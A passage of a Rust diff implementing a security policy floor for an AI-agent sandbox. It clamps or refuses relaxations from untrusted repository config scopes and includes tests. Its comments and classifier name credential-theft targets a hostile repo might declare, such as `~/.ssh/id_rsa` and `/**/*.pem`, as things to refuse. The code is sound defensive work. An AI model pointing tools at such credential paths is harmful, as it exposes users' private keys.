+            Self::WorkspaceRelative => "workspace-relative",
+            Self::HomeAnchored => "home-anchored",
+            Self::Absolute => "absolute",
+            Self::ParentTraversal => "parent-traversal",
+            Self::WideGlob => "wide-glob",
+        }
+    }
+
+    /// Whether an untrusted scope may declare a source of this shape.
+    pub const fn permitted_from_untrusted_scope(self) -> bool {
+        match self {
+            Self::WorkspaceRelative => true,
+            Self::HomeAnchored | Self::Absolute | Self::ParentTraversal | Self::WideGlob => false,
+        }
+    }
+}
+
+impl fmt::Display for PathSourceClass {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        f.write_str(self.id())
+    }
+}
+
+/// Classify a declared path/glob source by shape.
+///
+/// # The order of these tests is a precedence claim, and it is deliberate
+///
+/// An entry can be several things at once (`~/../x`, `/**/*.pem`), so the first
+/// matching class is the one reported. Home and absolute are tested **before**
+/// traversal and globbing because they name the escape that actually matters for
+/// a diagnostic: `~/.ssh/../.ssh/id_rsa` is a home-anchored source, and calling it
+/// a parent-traversal source would send a reader looking for the wrong defect.
+/// Every class is refused from an untrusted scope, so the ordering changes the
+/// *reason*, never the verdict — which is why this is stated as a precedence
+/// claim rather than an ordering one.
+pub fn classify_path_source(raw: &str) -> PathSourceClass {
+    let value = raw.trim();
+    if value.starts_with('~') {
+        return PathSourceClass::HomeAnchored;
+    }
+    if is_absolute_source(value) {
+        return PathSourceClass::Absolute;
+    }
+    if has_parent_component(value) {
+        return PathSourceClass::ParentTraversal;
+    }
+    if value.contains("**") {
+        return PathSourceClass::WideGlob;
+    }
+    PathSourceClass::WorkspaceRelative
+}
+
+/// Whether a source string is root-anchored. Covers POSIX roots, Windows drive
+/// letters and UNC/verbatim prefixes, because a config file is portable and a
+/// `C:\Users\alice\.ssh` source from a repo scope is the same defect as `/home/…`.
+fn is_absolute_source(value: &str) -> bool {
+    if value.starts_with('/') || value.starts_with('\\') {
+        return true;
+    }
+    let bytes = value.as_bytes();
+    bytes.len() >= 3
+        && bytes[0].is_ascii_alphabetic()
+        && bytes[1] == b':'
+        && (bytes[2] == b'/' || bytes[2] == b'\\')
+}
+
+/// Whether any path component is exactly `..`.
+///
+/// Component-wise rather than `contains("..")`, so a legitimate `my..file` is not
+/// refused and `a/../../etc` still is.
+fn has_parent_component(value: &str) -> bool {
+    value.split(['/', '\\']).any(|component| component == "..")
+}
+
+/// One key's requested history, lowest precedence first.
+///
+/// This is the ordered `(scope, value)` history `config-core` already records in
+/// `Provenance::changes[key]` — the same input `ah_extensions::floor` consumes.
+/// The floor does not invent a second provenance path.
+#[derive(Clone, Debug)]
+pub struct KeyRequest {
+    /// The key.
+    pub key: SecurityCriticalKey,
+    /// Ordered `(scope, requested value)` history, **lowest precedence first**.
+    pub history: Vec<(ScopeRef, SecurityValue)>,
+}
+
+impl KeyRequest {
+    /// A request with a single contributing scope.
+    pub fn single(key: SecurityCriticalKey, scope: ScopeRef, value: SecurityValue) -> Self {
+        Self {
+            key,
+            history: vec![(scope, value)],
+        }
+    }
+
+    /// A key no scope set.
+    pub fn unset(key: SecurityCriticalKey) -> Self {
+        Self {
+            key,
+            history: Vec::new(),
+        }
+    }
+}
+
+/// The session-level policy applied **after** every configuration scope.
+///
+/// The grant is not a scope, so it is not in the precedence list; it arrives here
+/// and is applied last. That is what makes "non-overridable" structural rather
+/// than a matter of getting a precedence number right.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+pub struct SessionPolicy {
+    /// Whether a third-party BYOS grant is in force.
+    pub grant: ThirdPartyGrantPresence,
+}
+
+impl SessionPolicy {
+    /// A session with no third-party grant.
+    pub const UNRESTRICTED: Self = Self {
+        grant: ThirdPartyGrantPresence::Absent,
+    };
+    /// A session under a third-party grant.
+    pub const THIRD_PARTY: Self = Self {
+        grant: ThirdPartyGrantPresence::Present,
+    };
+
+    /// Read the grant marker from the environment.
+    ///
+    /// The **only** env read in this module, and the reason `rest_branch_cmd`'s
+    /// one-off `third_party_grant_active()` can be routed through the floor rather
+    /// than reading `AH_THIRD_PARTY_GRANT` itself.
+    pub fn from_env() -> Self {
+        Self {
+            grant: crate::session_trust::third_party_grant_presence_from_env(),
+        }
+    }
+}
+
+/// What the floor did to one key.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub enum Constraint {
+    /// The requested value (or the absence of one) stands.
+    Honoured,
+    /// A lower-trust scope's relaxation was clamped back to a trusted scope's
+    /// stricter value.
+    ClampedToScopeFloor {
+        /// The untrusted scope whose relaxation was dropped.
+        by_scope: String,
+        /// The trusted scope whose value won instead, when one set it.
+        floor_scope: Option<String>,
+    },
+    /// Nothing was requested and the grant floor supplied the value.
+    PinnedByGrantFloor,
+    /// Refused. No effective value is produced — the caller must not launch.
+    Refused(FloorRefusal),
+}
+
+/// A typed floor refusal.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub struct FloorRefusal {
+    /// The stable refusal id, reported to the operator.
+    pub kind: FloorRefusalKind,
+    /// The key that violated the floor.
+    pub key: SecurityCriticalKey,
+    /// The rendered requested value.
+    pub requested: String,
+    /// The scope that requested it, when a scope did.
+    pub scope: Option<String>,
+    /// The value the floor requires, rendered, when the floor names one.
+    pub required: Option<String>,
+}
+
+impl fmt::Display for FloorRefusal {
+    fn fmt(&self, f: &mut fmt::Formatter<'_>) -> fmt::Result {
+        write!(
+            f,
+            "{id}: refusing to launch — `{key}` was requested as {requested}",
+            id = self.kind.id(),
+            key = self.key.dotted(),
+            requested = self.requested,
+        )?;
+        if let Some(scope) = &self.scope {
+            write!(f, " by {scope} scope")?;
+        }
+        match &self.required {
+            Some(required) => write!(
+                f,
+                ", but a third-party BYOS grant requires {required} and its policy floor \
+                 cannot be relaxed by configuration, environment or flags"
+            ),
+            None => write!(
+                f,
+                ", which a third-party BYOS grant's policy floor forbids; the floor cannot \
+                 be relaxed by configuration, environment or flags"
+            ),
+        }
+    }
+}
+
+impl std::error::Error for FloorRefusal {}
+
+/// One row of the `--explain-security` report: requested, requesting scope, and
+/// the constrained effective value.
+#[derive(Clone, Debug, Eq, PartialEq)]
+pub struct KeyOutcome {
+    /// The key.
+    pub key: SecurityCriticalKey,
+    /// What the winning scope asked for, if any scope did.
+    pub requested: Option<SecurityValue>,
+    /// The scope that asked for it.
+    pub requesting_scope: Option<ScopeRef>,
+    /// The effective value after the lattice and the floor. `None` on a refusal —
+    /// **never** the requested value, which is the fail-open shape this exists to
+    /// prevent.
+    pub effective: Option<SecurityValue>,
+    /// What the floor did.
+    pub constraint: Constraint,
+}
+
+impl KeyOutcome {
+    /// The refusal, if this key was refused.
+    pub fn refusal(&self) -> Option<&FloorRefusal> {
+        match &self.constraint {
+            Constraint::Refused(refusal) => Some(refusal),
+            _ => None,
+        }
+    }
+}
+
+/// The result of applying the floor to a set of keys.
+#[derive(Clone, Debug, Default)]
+pub struct PolicyFloorReport {
+    /// One row per key evaluated, in the order given.
+    pub rows: Vec<KeyOutcome>,
+}
+
+impl PolicyFloorReport {
+    /// Every refusal, in row order.
+    pub fn refusals(&self) -> Vec<&FloorRefusal> {
+        self.rows.iter().filter_map(KeyOutcome::refusal).collect()
+    }
+
+    /// The first refusal, if any — the one a launch gate reports.
+    pub fn first_refusal(&self) -> Option<&FloorRefusal> {
+        self.rows.iter().find_map(KeyOutcome::refusal)
+    }
+
+    /// The row for one key.
+    pub fn row(&self, key: SecurityCriticalKey) -> Option<&KeyOutcome> {
+        self.rows.iter().find(|row| row.key == key)
+    }
+
+    /// `Err` with the first refusal when the floor refuses, `Ok(())` otherwise.
+    ///
+    /// A launch gate calls this **before** any side effect.
+    pub fn into_result(&self) -> Result<(), FloorRefusal> {
+        match self.first_refusal() {
+            Some(refusal) => Err(refusal.clone()),
+            None => Ok(()),
+        }
+    }
+}
+
+/// Apply the monotonic scope lattice, then the enforced grant floor, to every key.
+///
+/// **The order is the deliverable.** The scope lattice runs first, so a trusted
+/// scope's stricter value replaces an untrusted scope's relaxation; the grant
+/// floor runs *last* on the result, so nothing a scope says can move it. A row's
+/// [`Constraint`] records which of the two acted.
+pub fn apply_policy_floor(requests: &[KeyRequest], session: SessionPolicy) -> PolicyFloorReport {
+    PolicyFloorReport {
+        rows: requests.iter().map(|request| evaluate_key(request, session)).collect(),
+    }
+}
+
+/// Evaluate one key. Split out so a test can drive a single key without building
+/// a whole report, and so the two stages are visible in one place.
+fn evaluate_key(request: &KeyRequest, session: SessionPolicy) -> KeyOutcome {
+    let key = request.key;
+    let winner = request.history.last();
+    let requested = winner.map(|(_, value)| value.clone());
+    let requesting_scope = winner.map(|(scope, _)| scope.clone());
+
+    // Stage 1 — the monotonic scope lattice.
+    let (after_scopes, scope_constraint) = apply_scope_floor(request);
+
+    // Stage 2 — the enforced grant floor, applied LAST.
+    let (effective, grant_constraint) = apply_grant_floor(
+        key,
+        after_scopes,
+        requesting_scope.as_ref(),
+        requested.as_ref(),
+        session,
+    );
+
+    let constraint = match grant_constraint {
+        Some(constraint) => constraint,
+        None => scope_constraint,
+    };
+
+    KeyOutcome {
+        key,
+        requested,
+        requesting_scope,
+        effective,
+        constraint,
+    }
+}
+
+/// Stage 1: the monotonic scope lattice.
+///
+/// Returns the value after clamping, plus the [`Constraint`] describing whether a
+/// clamp happened. An untrusted winning scope whose value is **weaker** than the
+/// strictest value any trusted scope requested is clamped to that trusted value;
+/// with no trusted value, a boolean or list key is clamped to its own safe value,
+/// and an [`Monotonicity::Unordered`] key is reported rather than clamped.
+pub fn apply_scope_floor(request: &KeyRequest) -> (Option<SecurityValue>, Constraint) {
+    let Some((winner_scope, winner_value)) = request.history.last() else {
+        return (None, Constraint::Honoured);
+    };
+    if winner_scope.tier.may_relax_without_grant() {
+        return (Some(winner_value.clone()), Constraint::Honoured);
+    }
+
+    // The strictest value any trusted scope asked for.
+    let mut floor: Option<(&ScopeRef, &SecurityValue)> = None;
+    for (scope, value) in &request.history {
+        if !scope.tier.is_trusted_for_extras_floor() {
+            continue;
+        }
+        floor = match floor {
+            None => Some((scope, value)),
+            Some((prev_scope, prev_value)) => {
+                if is_stricter(request.key, value, prev_value) {
+                    Some((scope, value))
+                } else {
+                    Some((prev_scope, prev_value))
+                }
+            }
+        };
+    }
+
+    match floor {
+        // A trusted scope named a value: the untrusted winner may only be stricter.
+        Some((floor_scope, floor_value)) => {
+            if is_stricter(request.key, winner_value, floor_value) || winner_value == floor_value {
+                (Some(winner_value.clone()), Constraint::Honoured)
+            } else {
+                (
+                    Some(floor_value.clone()),
+                    Constraint::ClampedToScopeFloor {
+                        by_scope: winner_scope.tag.clone(),
+                        floor_scope: Some(floor_scope.tag.clone()),
+                    },
+                )
+            }
+        }
+        // No trusted scope named one: fall back to the key's own safe value where
+        // the lattice defines one.
+        None => match intrinsic_safe_value(request.key) {
+            Some(safe) => {
+                if is_stricter(request.key, winner_value, &safe) || *winner_value == safe {
+                    (Some(winner_value.clone()), Constraint::Honoured)
+                } else {
+                    (
+                        Some(safe),
+                        Constraint::ClampedToScopeFloor {
+                            by_scope: winner_scope.tag.clone(),
+                            floor_scope: None,
+                        },
+                    )
+                }
+            }
+            None => (Some(winner_value.clone()), Constraint::Honoured),
+        },
+    }
+}
+
+/// The safe value a key falls back to when no trusted scope named one.
+///
+/// `None` when the key declares [`AbsentFloor::LowerScopeStands`] (its safe value
+/// is not its default, so there is nothing to be stricter than), and `None` for
+/// keys with no lattice order at all — guessing one would be a silent relaxation
+/// for half the domain, which is exactly why `Configuration.md` says
+/// `agent-session-user` is disclosed and pinned rather than clamped.
+fn intrinsic_safe_value(key: SecurityCriticalKey) -> Option<SecurityValue> {
+    if key.absent_floor() == AbsentFloor::LowerScopeStands {
+        return None;
+    }
+    match key.lattice() {
+        Monotonicity::BoolSafe(safe) => Some(SecurityValue::Bool(safe)),
+        Monotonicity::Ladder(rungs) => rungs.last().map(|s| SecurityValue::text(*s)),
+        Monotonicity::GrowIsRelaxing => Some(SecurityValue::List(Vec::new())),
+        // Growing tightens, so the safe fallback is "whatever was asked for" —
+        // there is no strictest finite list.
+        Monotonicity::GrowIsTightening | Monotonicity::Unordered => None,
+    }
+}
+
+/// Whether `candidate` is **strictly stricter** than `reference` for this key.
+///
+/// Exhaustive over [`Monotonicity`] and over the [`SecurityValue`] shapes that
+/// each one admits. A shape mismatch (a `Bool` compared against a `Text`) is
+/// **not** stricter: a comparison that cannot be made must not answer "safe".
+pub fn is_stricter(
+    key: SecurityCriticalKey,
+    candidate: &SecurityValue,
+    reference: &SecurityValue,
+) -> bool {
+    match (key.lattice(), candidate, reference) {
+        (Monotonicity::BoolSafe(safe), SecurityValue::Bool(c), SecurityValue::Bool(r)) => {
+            *c == safe && *r != safe
+        }
+        (Monotonicity::Ladder(rungs), SecurityValue::Text(c), SecurityValue::Text(r)) => {
+            match (rung_index(rungs, c), rung_index(rungs, r)) {
+                (Some(ci), Some(ri)) => ci > ri,
+                // A spelling off the ladder is unordered: neither stricter nor
+                // weaker. Treating an unknown spelling as stricter would let a
+                // typo clamp a real value away.
+                _ => false,
+            }
+        }
+        (Monotonicity::GrowIsRelaxing, SecurityValue::List(c), SecurityValue::List(r)) => {
+            is_proper_subset(c, r)
+        }
+        (Monotonicity::GrowIsTightening, SecurityValue::List(c), SecurityValue::List(r)) => {
+            is_proper_subset(r, c)
+        }
+        (Monotonicity::Unordered, _, _) => false,
+        // Shape mismatches, and shapes a lattice does not admit.
+        _ => false,
+    }
+}
+
+/// The index of a spelling on a ladder, compared **exactly**.
+fn rung_index(rungs: &[&str], value: &str) -> Option<usize> {
+    rungs.iter().position(|rung| *rung == value)
+}
+
+/// Whether every element of `small` is in `big` and `big` has one `small` lacks.
+///
+/// # Why this is set-based and not two `Vec::contains` sweeps
+///
+/// Both lists are **attacker-supplied**: `sandbox.rw-paths` and the
+/// `[[secret-shielding.secrets]]` sources come from a repository's own
+/// `.agents/config.toml`. The obvious spelling —
+/// `small.iter().all(|i| big.contains(i)) && big.iter().any(|i| !small.contains(i))`
+/// — is O(n·m) in the two list lengths, so a repo shipping two 20 000-entry path
+/// lists costs 4·10⁸ string comparisons *inside the security check that exists to
+/// refuse that config*. Hashing both sides makes it O(n+m).
+///
+/// Axis 4 of the census found this: the first three axes interrogate predicates
+/// and none of them asks what hostile input does to the process.
+/// `t_a_hostile_path_list_does_not_make_the_floor_quadratic` is the probe.
+fn is_proper_subset(small: &[String], big: &[String]) -> bool {
+    let big_set: HashSet<&String> = big.iter().collect();
+    let small_set: HashSet<&String> = small.iter().collect();
+    small_set.iter().all(|item| big_set.contains(*item))
+        && big_set.iter().any(|item| !small_set.contains(*item))
+}
+
+/// Stage 2: the enforced grant floor, applied **last**.
+///
+/// Returns `(effective, Some(constraint))` when the floor acted, and
+/// `(value, None)` when it did not — so the caller keeps stage 1's constraint in
+/// that case. On a refusal the effective value is `None`: a refused resolution
+/// must never fall back to the permissive value, which is the sharpest failure
+/// shape in this area (M16 census row LP04).
+///
+/// # The floor judges the REQUEST, not only the clamped value
+///
+/// The first draft judged only stage 1's output, and that quietly converted the
+/// deliverable's *"each item a hard launch gate that refuses rather than
+/// downgrades"* into its opposite: stage 1 had already clamped a hostile repo's
+/// `debug = true` to `false`, so stage 2 saw a conforming value and the launch
+/// proceeded with the relaxation **silently downgraded** — the exact outcome the
+/// ledger forbids. Three of this module's own tests caught it on the first run.
+///
+/// So the floor checks **both** the requested value and stage 1's output, and
+/// refuses if either violates it. Both are needed, and neither alone suffices:
+///
+/// - the **request** is what a scope actually asked for, and refusing it is what
+///   makes the outcome visible rather than a downgrade;
+/// - the **clamped value** can violate the floor where the request does not.
+///   `is_proper_subset` gives a concrete case: a repo asking for
+///   `rw-paths = ["build"]` against a user scope's `["~/.ssh"]` is *not* a subset,
+///   so the lattice clamps to the user's list — and the effective value then
+///   escapes the workspace while the request never did.
+fn apply_grant_floor(
+    key: SecurityCriticalKey,
+    after_scopes: Option<SecurityValue>,
+    requesting_scope: Option<&ScopeRef>,
+    requested: Option<&SecurityValue>,
+    session: SessionPolicy,
+) -> (Option<SecurityValue>, Option<Constraint>) {
+    if session.grant == ThirdPartyGrantPresence::Absent {
+        // Even with no grant, an untrusted scope may not turn the proxy into a
+        // host-secret ingestion oracle. This tier check is scope-driven, not
+        // grant-driven (Configuration.md §"Trust-tiered secret-shielding
+        // sources"), so it runs whatever the marker says.
+        if let Some(refusal) = untrusted_source_refusal(key, requesting_scope, requested) {
+            return (None, Some(Constraint::Refused(refusal)));
+        }
+        return (after_scopes, None);
+    }
+
+    let floor = key.grant_floor();
+    // The request first, so the diagnostic names what a scope asked for rather
+    // than what the lattice left behind.
+    let violation = floor_violation(floor, requested, requesting_scope)
+        .or_else(|| floor_violation(floor, after_scopes.as_ref(), requesting_scope));
+    if let Some((kind, required)) = violation {
+        return (
+            None,
+            Some(Constraint::Refused(FloorRefusal {
+                kind,
+                key,
+                requested: requested
+                    .map(SecurityValue::to_string)
+                    .unwrap_or_else(|| "(unset)".to_string()),
+                scope: requesting_scope.map(|scope| scope.tag.clone()),
+                required,
+            })),
+        );
+    }
+    match (&after_scopes, grant_pinned_value(floor)) {
+        // Nothing was requested and the floor names a value: it supplies it.
+        (None, Some(pinned)) => (Some(pinned), Some(Constraint::PinnedByGrantFloor)),
+        _ => (after_scopes, None),
+    }
+}
+
+/// Whether one value violates a grant floor, and what the floor requires instead.
+///
+/// `None` for an absent value: an absence is pinned by
+/// [`grant_pinned_value`], never refused — a schema default nobody wrote is not a
+/// request, and refusing one would make every third-party launch fail on a key
+/// the config never mentions.
+fn floor_violation(
+    floor: GrantFloor,
+    value: Option<&SecurityValue>,
+    requesting_scope: Option<&ScopeRef>,
+) -> Option<(FloorRefusalKind, Option<String>)> {
+    match floor {
+        GrantFloor::Pin { required, refusal } => match value? {
+            SecurityValue::Text(text) if text == required => None,
+            _ => Some((refusal, Some(format!("{required:?}")))),
+        },
+        GrantFloor::PinBool { required, refusal } => match value? {
+            SecurityValue::Bool(flag) if *flag == required => None,
+            _ => Some((refusal, Some(required.to_string()))),
+        },
+        GrantFloor::Forbid {
+            forbidden,
+            floor: _,
+            refusal,
+        } => match value? {
+            SecurityValue::Text(text) if text == forbidden => {
+                Some((refusal, Some(format!("anything other than {forbidden:?}"))))
+            }
+            _ => None,
+        },
+        GrantFloor::WorkspaceRelativeOnly { refusal } => {
+            let (entry, class) = escaping_entry(value)?;
+            Some((
+                refusal,
+                Some(format!(
+                    "workspace-relative entries only (got a {class} entry {entry:?})"
+                )),
+            ))
+        }
+        GrantFloor::ConfiguredScopesOnly { refusal } => {
+            value?;
+            match requesting_scope.map(|scope| scope.tier) {
+                Some(ConfigScopeTier::Untrusted) | Some(ConfigScopeTier::InvokingUser) => {
+                    Some((refusal, None))
+                }
+                Some(ConfigScopeTier::Configured) | None => None,
+            }
+        }
+        GrantFloor::LatticeOnly => None,
+    }
+}
+
+/// The value a grant floor supplies when **no** scope requested one.
+///
+/// `None` for the floors that constrain a value's shape or its scope rather than
+/// naming one: there is no "the" workspace-relative path list and no default
+/// branch hook, so an absent value stays absent.
+fn grant_pinned_value(floor: GrantFloor) -> Option<SecurityValue> {
+    match floor {
+        GrantFloor::Pin { required, .. } => Some(SecurityValue::text(required)),
+        GrantFloor::PinBool { required, .. } => Some(SecurityValue::Bool(required)),
+        GrantFloor::Forbid { floor, .. } => Some(SecurityValue::text(floor)),
+        GrantFloor::WorkspaceRelativeOnly { .. }
+        | GrantFloor::ConfiguredScopesOnly { .. }
+        | GrantFloor::LatticeOnly => None,
+    }
+}
+
+/// The scope-tiered (not grant-tiered) secret-source refusal.
+///
+/// A repo scope may declare secret sources only inside the workspace, in **every**
+/// session — a hostile repository does not need a third-party grant to point the
+/// proxy at `~/.ssh/id_rsa`.
+fn untrusted_source_refusal(
+    key: SecurityCriticalKey,
+    requesting_scope: Option<&ScopeRef>,
+    requested: Option<&SecurityValue>,
+) -> Option<FloorRefusal> {
+    if key != SecurityCriticalKey::SecretShieldingSources {
+        return None;
+    }
+    if requesting_scope.map(|scope| scope.tier) != Some(ConfigScopeTier::Untrusted) {
+        return None;
+    }
+    let (entry, class) = escaping_entry(requested)?;
+    Some(FloorRefusal {
+        kind: FloorRefusalKind::UntrustedSecretSourceForbidden,
+        key,
+        requested: requested.map(SecurityValue::to_string).unwrap_or_else(|| "(unset)".to_string()),
+        scope: requesting_scope.map(|scope| scope.tag.clone()),
+        required: Some(format!(
+            "workspace-relative entries only (got a {class} entry {entry:?})"
+        )),
+    })
+}
+
+/// The first list entry that is not workspace-relative, with its class.
+///
+/// A non-list value cannot be checked entry-wise; it yields `None` rather than a
+/// refusal, and the shape mismatch is visible in the report's `requested` column.
+fn escaping_entry(value: Option<&SecurityValue>) -> Option<(String, PathSourceClass)> {
+    let SecurityValue::List(entries) = value? else {
+        return None;
+    };
+    entries.iter().find_map(|entry| {
+        let class = classify_path_source(entry);
+        (!class.permitted_from_untrusted_scope()).then(|| (entry.clone(), class))
+    })
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn untrusted(tag: &str) -> ScopeRef {
+        ScopeRef::new(tag, ConfigScopeTier::Untrusted)
+    }
+    fn configured(tag: &str) -> ScopeRef {
+        ScopeRef::new(tag, ConfigScopeTier::Configured)
+    }
+    fn user_input(tag: &str) -> ScopeRef {
+        ScopeRef::new(tag, ConfigScopeTier::InvokingUser)
+    }
+
+    /// The key set is closed and its four faces agree.
+    ///
+    /// `ALL`, `dotted`, `lattice` and `grant_floor` all come out of one macro
+    /// declaration, so this asserts the property the macro buys rather than a
+    /// hand-maintained list: every key round-trips through its dotted spelling,
+    /// the spellings are unique, and the count is a literal transcribed
+    /// independently from the deliverable's key list.
+    #[test]
+    fn t_security_critical_key_set_is_closed_and_consistent() {
+        // Independently counted from the declaration: 10 sandbox keys
+        // (mode, profile, allow-network, debug, containers, vm, allow-kvm,
+        // rw-paths, overlay-paths, blacklist-paths), 3 secret-shielding
+        // (mode, patterns, secrets), 3 monitoring (profile, plaintext-artifacts,
+        // record-llm-bodies), 1 session trust class, 2 branch hooks, 3 extras
+        // (default, trust.unsigned, trust.require-signature), 1 network, 1
+        // agent-session-user.
+        assert_eq!(10 + 3 + 3 + 1 + 2 + 3 + 1 + 1, 24);
+        assert_eq!(SecurityCriticalKey::ALL.len(), 24);
+
+        let mut seen: Vec<&str> = Vec::new();
+        for key in SecurityCriticalKey::ALL {
+            let dotted = key.dotted();
+            assert!(
+                !seen.contains(&dotted),
+                "duplicate dotted spelling {dotted}"
+            );
+            seen.push(dotted);
+            assert_eq!(
+                SecurityCriticalKey::from_dotted(dotted),
+                Some(*key),
+                "{dotted} must round-trip"
+            );
+            assert_eq!(
+                classify_key(dotted),
+                KeyClass::SecurityCritical(*key),
+                "{dotted} must classify as security-critical"
+            );
+        }
+
+        // The negative half of the classification: an ordinary preference is not
+        // in the set. Without this the classifier could return
+        // `SecurityCritical` for everything and the sweep above would still pass.
+        for ordinary in [
+            "ui.theme",
+            "editor",
+            "terminal-multiplexer",
+            "browser-profile",
+            "log-level",
+            "sandbox",
+            "sandbox.mode.extra",
+            "",
+        ] {
+            assert_eq!(
+                classify_key(ordinary),
+                KeyClass::OrdinaryPreference,
+                "{ordinary} must not be security-critical"
+            );
+        }
+    }
+
+    /// The four shapes for an identity comparison, on the one equality the
+    /// milestone's floor rests on: the **named, versioned** sandbox profile.
+    ///
+    /// An unrelated negative (`"nonsense"`) cannot distinguish `==` from
+    /// `starts_with`/`contains`/a case-fold, and a version-suffix variant is the
+    /// shape a versioned name adds on top of the usual four.
+    #[test]
+    fn t_third_party_profile_name_is_compared_exactly() {
+        let key = SecurityCriticalKey::SandboxProfile;
+        let evaluate = |value: &str| {
+            evaluate_key(
+                &KeyRequest::single(key, configured("user"), SecurityValue::text(value)),
+                SessionPolicy::THIRD_PARTY,
+            )
+        };
+
+        // Positive control: the exact spelling is accepted, and stands as the
+        // effective value. Four refusals below are equally consistent with a
+        // floor that refuses everything.
+        let exact = evaluate(THIRD_PARTY_SANDBOX_PROFILE);
+        assert_eq!(exact.constraint, Constraint::Honoured);
+        assert_eq!(
+            exact.effective,
+            Some(SecurityValue::text(THIRD_PARTY_SANDBOX_PROFILE))
+        );
+
+        for bad in [
+            // 1. extension — with and without a separator boundary.
+            "third_party_native_minimal_v1_extra",
+            "third_party_native_minimal_v1x",
+            // 2. prefix.
+            "third_party_native_minimal_v",
+            "third_party_native",
+            // 3. empty, and whitespace — the value is NOT trimmed, because a
+            //    profile name with a stray space is a typo, and a typo must not
+            //    open the floor.
+            "",
+            " third_party_native_minimal_v1",
+            "third_party_native_minimal_v1 ",
+            // 4. case variants.
+            "Third_Party_Native_Minimal_V1",
+            "THIRD_PARTY_NATIVE_MINIMAL_V1",
+            // 5. the version dimension a versioned name adds.
+            "third_party_native_minimal_v2",
+            "third_party_native_minimal_v10",
+            // and the generic profiles the deliverable names explicitly.
+            "local",
+            "container",
+            "disabled",
+        ] {
+            let outcome = evaluate(bad);
+            let refusal = outcome.refusal().unwrap_or_else(|| panic!("{bad:?} must be refused"));
+            assert_eq!(
+                refusal.kind,
+                FloorRefusalKind::ThirdPartySandboxProfileRequired,
+                "{bad:?}"
+            );
+            // A refused resolution must NEVER carry the permissive value forward.
+            assert_eq!(outcome.effective, None, "{bad:?}");
+        }
+    }
+
+    /// The compound R3 invariant has two conjuncts, and each needs its own
+    /// negative control or one of them is vacuous.
+    #[test]
+    fn t_monitoring_and_shielding_are_two_independent_conjuncts() {
+        // Conjunct 1: the monitoring profile. `disabled` is what `--no-monitoring`
+        // requests; `degraded` is the "degraded monitoring profile" the ledger
+        // names separately.
+        for weak in ["disabled", "degraded", "default"] {
+            let outcome = evaluate_key(
+                &KeyRequest::single(
+                    SecurityCriticalKey::MonitoringProfile,
+                    user_input("command-line"),
+                    SecurityValue::text(weak),
+                ),
+                SessionPolicy::THIRD_PARTY,
+            );
+            let refusal = outcome.refusal().expect("a weak profile must be refused");
+            assert_eq!(refusal.kind, FloorRefusalKind::ThirdPartyMonitoringRequired);
+            assert_eq!(outcome.effective, None);
+        }
+        // …and its positive control at the same call site, one variable changed.
+        let ok = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::MonitoringProfile,
+                user_input("command-line"),
+                SecurityValue::text(THIRD_PARTY_MONITORING_PROFILE),
+            ),
+            SessionPolicy::THIRD_PARTY,
+        );
+        assert_eq!(ok.constraint, Constraint::Honoured);
+
+        // Conjunct 2: shielding mode. `off` refuses; BOTH non-off spellings are
+        // accepted, which is why this is a `Forbid` rather than a `Pin` — a pin
+        // would have made `strict` a violation.
+        let off = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::SecretShieldingMode,
+                configured("user"),
+                SecurityValue::text("off"),
+            ),
+            SessionPolicy::THIRD_PARTY,
+        );
+        assert_eq!(
+            off.refusal().expect("off must be refused").kind,
+            FloorRefusalKind::ThirdPartyMonitoringRequired
+        );
+        assert_eq!(off.effective, None);
+        for fine in ["on", "strict"] {
+            let outcome = evaluate_key(
+                &KeyRequest::single(
+                    SecurityCriticalKey::SecretShieldingMode,
+                    configured("user"),
+                    SecurityValue::text(fine),
+                ),
+                SessionPolicy::THIRD_PARTY,
+            );
+            assert_eq!(outcome.constraint, Constraint::Honoured, "{fine}");
+            assert_eq!(outcome.effective, Some(SecurityValue::text(fine)));
+        }
+        // An unset shielding mode is pinned to the floor rather than refused: the
+        // floor supplies a value where nothing was requested, and refuses only a
+        // request that violates it.
+        let unset = evaluate_key(
+            &KeyRequest::unset(SecurityCriticalKey::SecretShieldingMode),
+            SessionPolicy::THIRD_PARTY,
+        );
+        assert_eq!(unset.constraint, Constraint::PinnedByGrantFloor);
+        assert_eq!(unset.effective, Some(SecurityValue::text("on")));
+    }
+
+    /// The grant floor is applied **last**, and no scope tier can move it —
+    /// including the invoking user's own flags, which the Extras floor trusts.
+    ///
+    /// This is the tier distinction the milestone adds, so it is swept over all
+    /// three tiers rather than probed at one.
+    #[test]
+    fn t_grant_floor_outranks_every_scope_tier() {
+        for scope in [
+            untrusted("repo"),
+            untrusted("repo-user"),
+            user_input("environment"),
+            user_input("command-line"),
+            configured("user"),
+            configured("system"),
+        ] {
+            let outcome = evaluate_key(
+                &KeyRequest::single(
+                    SecurityCriticalKey::SandboxDebug,
+                    scope.clone(),
+                    SecurityValue::Bool(true),
+                ),
+                SessionPolicy::THIRD_PARTY,
+            );
+            assert_eq!(
+                outcome.refusal().map(|r| r.kind),
+                Some(FloorRefusalKind::ThirdPartyDebugForbidden),
+                "{scope} must not be able to set sandbox.debug under a grant"
+            );
+            assert_eq!(outcome.effective, None, "{scope}");
+        }
+
+        // The positive control on the same axis: with no grant, a CONFIGURED
+        // scope's `debug = true` is honoured. Without it, the six refusals above
+        // are equally consistent with a floor that refuses `debug = true` always.
+        let no_grant = evaluate_key(
+            &KeyRequest::single(
+                SecurityCriticalKey::SandboxDebug,
+                configured("user"),
+                SecurityValue::Bool(true),
+            ),
+            SessionPolicy::UNRESTRICTED,
+        );
+        assert_eq!(no_grant.constraint, Constraint::Honoured);
+        assert_eq!(no_grant.effective, Some(SecurityValue::Bool(true)));
+    }
+
+    /// Stage 1 on its own: an untrusted scope may narrow, never relax.
+    #[test]
+    fn t_untrusted_scope_may_narrow_but_never_relax() {
+        // Relax: user says `strict`, repo says `off` → clamped back to `strict`.
+        let relax = KeyRequest {
+            key: SecurityCriticalKey::SecretShieldingMode,
+            history: vec![
+                (configured("user"), SecurityValue::text("strict")),
+                (untrusted("repo"), SecurityValue::text("off")),
+            ],
+        };
+        let (value, constraint) = apply_scope_floor(&relax);
+        assert_eq!(value, Some(SecurityValue::text("strict")));
+        assert_eq!(
+            constraint,
+            Constraint::ClampedToScopeFloor {
